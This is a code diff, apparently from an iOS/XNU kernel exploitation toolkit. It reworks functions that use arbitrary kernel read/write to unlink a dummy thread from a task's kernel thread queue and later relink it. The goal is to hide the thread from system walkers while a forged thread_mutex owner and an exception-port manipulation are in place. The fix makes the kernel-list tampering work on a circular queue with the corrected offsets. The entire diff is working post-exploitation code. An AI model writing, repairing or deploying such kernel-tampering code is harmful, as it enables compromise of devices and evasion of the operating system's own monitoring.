@@ -6562,86 +6562,106 @@ typedef struct {
 } RCDuoGuardArmPlan;
 
 /*
- * v7.3: hide the dummy thread from task_threads / thread_info walkers during
+ * v7.4: hide the dummy thread from task_threads / thread_info walkers during
  * the forged-mutex window.  PerfPowerServices' PLCoalitionAgent walks the
  * app's listed threads to account CPU time; it locks each thread's
  * thread_mutex, so the forged dummy owner blocks it.  While blocked it can
  * hold the power / ANE lock the worker's model loads need, which is the
  * v5.7-style deadlock that starves watchdogd (seen again on the 7.2 setup
- * session).  Take the dummy off the task's thread list (LIST-style next at
- * thread_task_threads, back-pointer slot at +8) for the window and put it
- * back afterwards.  Validation is strict: any surprise layout leaves the
- * thread linked and the dance behaves exactly as before.
+ * session).  Take the dummy off the task's thread list for the window and
+ * put it back afterwards.
+ *
+ * XNU's task->threads is a circular queue_head_t: every thread's
+ * thread_task_threads.next (+0x418) and .prev (+8) hold thread pointers,
+ * and the sentinel is the queue head itself (task + task_threads; its next
+ * lives at +0 and its prev at +8) - the v7.3 LIST-style back-pointer
+ * validation never matched and skipped every time.  Validation is strict:
+ * the two neighbour links must both point at the dummy (tag-masked compare),
+ * otherwise nothing is touched and the dance behaves exactly as before.
  */
+typedef struct {
+    uint64_t slotA, expectA;   /* prev->next slot and the value it held   */
+    uint64_t slotB, expectB;   /* next->prev slot and the value it held   */
+} RCDuoTROHiddenLinks;
+
+static BOOL RCDuoTROSameNode(uint64_t a, uint64_t b) {
+    return a == b || (a & ~kDuoTagMask) == (b & ~kDuoTagMask);
+}
+
 static BOOL RCDuoTRODummyUnlink(uint64_t selfTask, uint64_t dummyThread,
-                                uint64_t *prevSlotOut, uint64_t *nextOut,
+                                RCDuoTROHiddenLinks *out,
                                 krw_log_block_t logger) {
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     uint64_t listHead = selfTask + o->task_threads;
-    uint64_t rawNext = 0, rawPrev = 0, check = 0, next = 0, prev = 0;
-    if (!dummyThread || !listHead || !prevSlotOut || !nextOut) return NO;
+    uint64_t rawNext = 0, rawPrev = 0, check = 0;
+    uint64_t prevNextSlot = 0, nextPrevSlot = 0;
+    if (!dummyThread || !listHead || !out) return NO;
     if (!RCRead64(dummyThread + o->thread_task_threads, &rawNext, NULL,
                   @"dummy thread list next") ||
         !RCRead64(dummyThread + o->thread_task_threads + 8, &rawPrev, NULL,
-                  @"dummy thread list prev"))
-        return NO;
-    prev = RCPointerForAccess(rawPrev);
-    if (!RCIsKernelPointer(prev)) return NO;
-    if (!RCReadPointer(prev, &check, NULL, @"dummy prev slot") ||
-        check != dummyThread)
-        return NO;
-    if (rawNext != 0) {
-        next = RCPointerForAccess(rawNext);
-        if (!RCIsKernelPointer(next) || next == listHead)
-            return NO; /* circular sentinel or junk: leave it linked */
-        if (!RCReadPointer(next + o->thread_task_threads + 8, &check, NULL,
-                           @"dummy next backlink") ||
-            check != dummyThread)
-            return NO;
+                  @"dummy thread list prev")) {
+        rawNext = 0; rawPrev = 0;
+        goto skip;
     }
-    if (!RCWrite64(prev, rawNext, NULL, @"dummy unlink prev slot"))
+    if (RCDuoTROSameNode(rawPrev, listHead)) {
+        prevNextSlot = listHead;
+    } else {
+        uint64_t prev = RCPointerForAccess(rawPrev);
+        if (!RCIsKernelPointer(prev)) goto skip;
+        prevNextSlot = prev + o->thread_task_threads;
+    }
+    if (RCDuoTROSameNode(rawNext, listHead)) {
+        nextPrevSlot = listHead + 8;
+    } else {
+        uint64_t next = RCPointerForAccess(rawNext);
+        if (!RCIsKernelPointer(next)) goto skip;
+        nextPrevSlot = next + o->thread_task_threads + 8;
+    }
+    if (!RCReadPointer(prevNextSlot, &check, NULL, @"dummy prev->next") ||
+        !RCDuoTROSameNode(check, dummyThread))
+        goto skip;
+    if (!RCReadPointer(nextPrevSlot, &check, NULL, @"dummy next->prev") ||
+        !RCDuoTROSameNode(check, dummyThread))
+        goto skip;
+    if (!RCWrite64(prevNextSlot, rawNext, NULL, @"dummy unlink prev->next"))
         return NO;
-    if (rawNext != 0 &&
-        !RCWrite64(next + o->thread_task_threads + 8, prev, NULL,
-                   @"dummy unlink next backlink"))
+    if (!RCWrite64(nextPrevSlot, rawPrev, NULL, @"dummy unlink next->prev"))
         return NO;
-    *prevSlotOut = prev;
-    *nextOut = next;
+    out->slotA = prevNextSlot;
+    out->expectA = rawNext;
+    out->slotB = nextPrevSlot;
+    out->expectB = rawPrev;
     RCLog(logger,
-        @"RC DUO TRO dummy-unlink prev=0x%016llx next=0x%016llx head=0x%016llx",
-        prev, next, listHead);
+        @"RC DUO TRO dummy-unlink slotA=0x%016llx slotB=0x%016llx prev=0x%016llx next=0x%016llx head=0x%016llx",
+        prevNextSlot, nextPrevSlot, rawPrev, rawNext, listHead);
     return YES;
+skip:
+    RCLog(logger,
+        @"RC DUO TRO dummy-unlink skipped=1 prev=0x%016llx next=0x%016llx head=0x%016llx",
+        rawPrev, rawNext, listHead);
+    return NO;
 }
 
-static BOOL RCDuoTRODummyRelink(uint64_t dummyThread, uint64_t prevSlot,
-                                uint64_t next, krw_log_block_t logger) {
-    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
-    uint64_t rawCurrent = 0;
-    /* Only restore when nobody else edited the slot in the window. */
-    if (!RCRead64(prevSlot, &rawCurrent, NULL, @"dummy relink slot"))
+static BOOL RCDuoTRODummyRelink(uint64_t dummyThread,
+                                const RCDuoTROHiddenLinks *links,
+                                krw_log_block_t logger) {
+    uint64_t rawA = 0, rawB = 0;
+    if (!dummyThread || !links || !links->slotA || !links->slotB) return NO;
+    /* Only restore when both slots still hold what the unlink left there. */
+    if (!RCRead64(links->slotA, &rawA, NULL, @"dummy relink slotA") ||
+        !RCRead64(links->slotB, &rawB, NULL, @"dummy relink slotB"))
         return NO;
-    if (next == 0) {
-        if (rawCurrent != 0) return NO;
-    } else if (rawCurrent == 0 || RCPointerForAccess(rawCurrent) != next) {
+    if (!RCDuoTROSameNode(rawA, links->expectA) ||
+        !RCDuoTROSameNode(rawB, links->expectB))
         return NO;
-    }
-    if (next != 0) {
-        uint64_t back = 0;
-        if (!RCReadPointer(next + o->thread_task_threads + 8, &back, NULL,
-                           @"dummy relink backlink") ||
-            back != prevSlot)
-            return NO;
-    }
-    if (!RCWrite64(prevSlot, dummyThread, NULL, @"dummy relink slot write"))
-        return NO;
-    if (next != 0 &&
-        !RCWrite64(next + o->thread_task_threads + 8,
-                   dummyThread + o->thread_task_threads, NULL,
-                   @"dummy relink backlink write"))
+    if (!RCWrite64(links->slotA, dummyThread, NULL,
+                   @"dummy relink slotA write") ||
+        !RCWrite64(links->slotB, dummyThread, NULL,
+                   @"dummy relink slotB write"))
         return NO;
     RCLog(logger,
-        @"RC DUO TRO dummy-relink prev=0x%016llx next=0x%016llx",
-        prevSlot, next);
+        @"RC DUO TRO dummy-relink slotA=0x%016llx slotB=0x%016llx",
+        links->slotA, links->slotB);
     return YES;
 }
 
@@ -6674,7 +6694,7 @@ static BOOL RCSetExceptionPortWithTRODance(
     BOOL wakeThreadReleased = NO;
     BOOL dummyLocked = NO;
     BOOL troDummyHidden = NO;
-    uint64_t troHiddenPrev = 0, troHiddenNext = 0;
+    RCDuoTROHiddenLinks troLinks = {0};
     BOOL readSessionOpen = NO;
     BOOL success = NO;
 
@@ -6839,11 +6859,8 @@ static BOOL RCSetExceptionPortWithTRODance(
     /* v7.3: unlink the dummy from the task thread list before the owner
      * store, so PerfPowerServices' thread walk cannot lock the forged
      * thread_mutex (and hold the ANE lock the worker needs). */
-    if (RCDuoTRODummyUnlink(selfTask, dummyThread, &troHiddenPrev,
-                            &troHiddenNext, logger)) {
+    if (RCDuoTRODummyUnlink(selfTask, dummyThread, &troLinks, logger)) {
         troDummyHidden = YES;
-    } else {
-        RCLog(logger, @"RC DUO TRO dummy-unlink skipped=1");
     }
     // Once the owner field may have changed, no Mach operation may target the
     // dummy until the ownerless handoff has been proved by readback. The
@@ -7203,8 +7220,7 @@ cleanup:
      * the mutex above).  A failure after the helper resumed leaves it
      * unlinked rather than re-exposing a forged mutex. */
     if (troDummyHidden && (success || !helperResumed)) {
-        if (!RCDuoTRODummyRelink(dummyThread, troHiddenPrev, troHiddenNext,
-                                 logger)) {
+        if (!RCDuoTRODummyRelink(dummyThread, &troLinks, logger)) {
             RCLog(logger, @"RC DUO TRO dummy-relink failed=1");
         }
         troDummyHidden = NO;
